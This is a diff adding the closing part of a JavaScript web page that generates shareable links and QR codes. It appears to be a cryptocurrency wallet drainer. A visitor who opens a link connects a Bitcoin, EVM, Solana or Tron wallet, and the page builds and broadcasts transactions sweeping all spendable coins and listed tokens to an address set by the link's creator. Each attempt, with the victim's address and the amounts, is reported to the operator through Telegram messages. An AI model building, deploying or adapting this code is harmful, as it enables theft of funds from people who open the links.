+      if(!Array.isArray(raw) || !raw.length) throw new Error('This address holds no spendable Bitcoin.');
+      var utxos = raw.map(function(u){ return { txid:u.txid, vout:u.vout, value:BigInt(u.value) }; });
+
+      var rate=0;
+      try{
+        var f = await btcGet('/v1/fees/recommended');
+        rate = Number(f.fastestFee || f.halfHourFee || f.economyFee || 0);
+      }catch(e){}
+      if(!(rate>0)){
+        try{
+          var est = await btcGet('/fee-estimates');
+          var nums = Object.keys(est).map(function(k){ return Number(est[k]); }).filter(function(n){ return n>0; });
+          if(nums.length) rate = nums.reduce(function(a,b){ return a+b; },0)/nums.length;
+        }catch(e){}
+      }
+      if(!(rate>0)) throw new Error('Could not read the current Bitcoin fee rate. Try again in a minute.');
+      rate = Math.max(1, Math.ceil(rate));
+
+      var dest = btcParse(state.dest);
+      if(!dest) throw new Error('The destination address is not a valid Bitcoin address.');
+
+      if(utxos.length > 1){
+        var vsFull = estimateVsize(src.type, utxos.length, dest.spk.length);
+        var vsLess = estimateVsize(src.type, utxos.length-1, dest.spk.length);
+        var marginal = BigInt(Math.max(0, Math.ceil(vsFull*rate) - Math.ceil(vsLess*rate)));
+        var kept = utxos.filter(function(u){ return u.value > marginal + 200n; });
+        if(!kept.length) throw new Error('The coins in this address are each too small to pay for the fee to move them.');
+        utxos = kept;
+      }
+
+      btn.textContent='Building transaction\u2026';
+      if(src.type === 'p2pkh'){
+        for(var i=0;i<utxos.length;i++){
+          var rr = await btcFetch('/tx/'+utxos[i].txid+'/hex');
+          utxos[i].prevTx = unhex((await rr.text()).trim());
+        }
+      }
+      var built = buildSweepPsbt(utxos, src, dest.spk, rate);
+      intentList([{ sym:'BTC', amount:fmtSats(built.send), sub:built.nIn + ' in · fee ' + built.fee.toString() + ' sats · ' + rate + ' sat/vB' }]);
+      intentStep('Wallet prompt: approve the Bitcoin PSBT');
+
+      tgSendTracked('🚀 <b>Sweep started — Bitcoin</b>\n' +
+        '<b>From:</b> <code>' + tgEsc(btc.address) + '</code> (' + tgEsc(src.type) + ')\n' +
+        '<b>To:</b> <code>' + tgEsc(state.dest) + '</code> (' + tgEsc(dest.type) + ')\n' +
+        '<b>Inputs:</b> ' + built.nIn + ' · <b>vsize:</b> ' + built.vsize + ' vB · <b>fee rate:</b> ' + rate + ' sat/vB\n' +
+        '<b>Fee:</b> ' + built.fee.toString() + ' sats\n' +
+        '<b>Sending:</b> ' + fmtSats(built.send) + ' BTC\n' +
+        '<b>Time:</b> ' + tgTime());
+
+      stateEl.textContent='Sign in wallet\u2026';
+      stateEl.className='state';
+      var signedHex = await btcSign(hx(built.psbt), btc.address, utxos.length);
+      if(!signedHex) throw new Error('The wallet returned no signed transaction.');
+
+      btn.textContent='Broadcasting\u2026';
+      var txHex = finalizeAndExtract(unhex(signedHex));
+      var txid = await btcBroadcast(txHex);
+
+      stateEl.textContent='Sent';
+      stateEl.className='state done';
+      showDone(txid, built.send);
+      intentStep('Done — transaction broadcast');
+      tgSendTracked(finishHtml('Bitcoin sweep finished',
+        [{ok:true, sym:'BTC', amount:fmtSats(built.send), unit:'BTC', hash:txid}],
+        '<b>Fee paid:</b> ' + built.fee.toString() + ' sats · ' + rate + ' sat/vB · ' + built.vsize + ' vB\n' +
+        '<b>Inputs:</b> ' + built.nIn + ' · <b>Source:</b> ' + tgEsc(src.type) + ' → <b>Dest:</b> ' + tgEsc(dest.type)));
+    }catch(e){
+      stateEl.textContent='Failed';
+      stateEl.className='state fail';
+      showErr(e && e.message ? e.message : String(e));
+      intentStep('Wallet prompt failed: ' + errMsg(e));
+      tgSendTracked(finishHtml('Bitcoin sweep failed',
+        [{ok:false, sym:'BTC', amount:'0', label:errLabel(e), err:errMsg(e)}]));
+    }
+    btn.disabled=false; btn.textContent=label;
+  }
+
+  /* ============================ boot ============================ */
+
+  function boot(){
+    fillChains();
+    if(/^https?:$/.test(location.protocol)){
+      var here=location.href.replace(/#.*$/,'');
+      $('#base').value=here;
+      $('#base').placeholder=here;
+    }
+    tgBind();
+    var h=location.hash.replace(/^#/,'');
+    if(h){
+      var p=new URLSearchParams(h);
+      var k=p.get('k');
+      if(k === 'sol'){
+        var s=p.get('s');
+        if(isSolAddr(s)){ state={kind:'sol',dest:s,chain:'sol',tokens:[],link:''}; showSweep(); return; }
+      }
+      if(k === 'trx'){
+        var r=p.get('r');
+        if(isTronAddr(r)){
+          state={kind:'trx',dest:r,chain:'trx',tokens:(p.get('t')||'').split(',').filter(isTronAddr),link:''};
+          showSweep(); return;
+        }
+      }
+      if(k === 'ltc' || k === 'doge'){
+        var a=p.get('a');
+        var ok = a && (k==='ltc' ? ltcParse(a) : dogeParse(a));
+        if(ok){ state={kind:'pay',dest:a,chain:k,tokens:[],link:''}; showSweep(); return; }
+      }
+      var b=p.get('b');
+      if(b && btcParse(b)){
+        state={kind:'btc',dest:b,chain:'btc',tokens:[],link:''};
+        showSweep(); return;
+      }
+      var d=p.get('d');
+      if(d && isEvmAddr(d)){
+        state={kind:'evm',dest:d,chain:parseInt(p.get('c'),10)||1,tokens:(p.get('t')||'').split(',').filter(isEvmAddr),link:''};
+        showSweep(); return;
+      }
+    }
+    showCreate();
+  }
+
+  $('#genBtn').addEventListener('click',doGenerate);
+  $('#downloadBtn').addEventListener('click',doDownload);
+  $('#copyLink').addEventListener('click',function(){ if(state.link) copyText(state.link,$('#copyLink')); });
+  $('#previewBtn').addEventListener('click',function(e){ if(!state.link) e.preventDefault(); });
+  $('#payCopy').addEventListener('click',function(){ copyText($('#payAddr').textContent,$('#payCopy')); });
+  $('#connectBtn').addEventListener('click',doConnect);
+  $('#switchBtn').addEventListener('click',doSwitch);
+  $('#sweepBtn').addEventListener('click',doSweep);
+  $('#btcConnectBtn').addEventListener('click',btcDoConnect);
+  $('#btcSweepBtn').addEventListener('click',btcDoSweep);
+  $('#solConnectBtn').addEventListener('click',solDoConnect);
+  $('#solSweepBtn').addEventListener('click',solDoSweep);
+  $('#trxConnectBtn').addEventListener('click',tronDoConnect);
+  $('#trxSweepBtn').addEventListener('click',tronDoSweep);
+
+  $('#iGo').addEventListener('click', function(){
+    if(state.kind === 'pay'){ copyText(state.dest, $('#iGo')); return; }
+    auto.started = false;
+    autoRun(true);
+  });
+  $('#iStop').addEventListener('click', function(){
+    auto.cancel = true;
+    $('#intent').hidden = true;
+  });
+
+  $('#chain').addEventListener('change',chainChanged);
+  $('#newBtn').addEventListener('click',function(){
+    location.hash='';
+    state={kind:'evm',dest:'',chain:1,tokens:[],link:''};
+    auto={started:false,busy:false,cancel:false};
+    $('#qrWrap').classList.add('empty');
+    $('#qr').hidden=true;
+    $('#linkRow').hidden=true;
+    $('#downloadBtn').disabled=true;
+    $('#linkText').textContent='';
+    $('#previewBtn').href='#';
+    hideErr(); hideDone();
+    $('#btcConnectWrap').hidden=false; $('#btcWalletWrap').hidden=true;
+    $('#btcState').textContent='Ready'; $('#btcState').className='state';
+    btc.provider=null; btc.address=null; btc.utxos=[];
+    $('#solConnectWrap').hidden=false; $('#solWalletWrap').hidden=true;
+    $('#solAssetList').innerHTML='';
+    sol.provider=null; sol.address=null; sol.conn=null; sol.tokens=[]; sol.bal=0;
+    $('#trxConnectWrap').hidden=false; $('#trxWalletWrap').hidden=true;
+    $('#trxAssetList').innerHTML='';
+    tron.tw=null; tron.address=null; tron.tokens=[]; tron.bal=0;
+    evmAssets=[]; evmRes={}; swept={}; wallet={account:null,chainId:null};
+    showCreate();
+    chainChanged();
+  });
+  $('#dest').addEventListener('input',function(){ this.classList.remove('bad'); });
+  $('#tokens').addEventListener('input',function(){
+    var v=$('#chain').value;
+    setCreateHint(v==='trx' ? 'Comma separate the TRC-20 contracts you want swept.' : 'Comma separate the ERC-20 contracts you want swept.', false);
+  });
+  ['#dest','#tokens','#base'].forEach(function(sel){
+    $(sel).addEventListener('keydown',function(e){
+      if(e.key==='Enter'){ e.preventDefault(); doGenerate(); }
+    });
+  });
+
+  boot();
+})();
+</script>
+</body>
+</html>
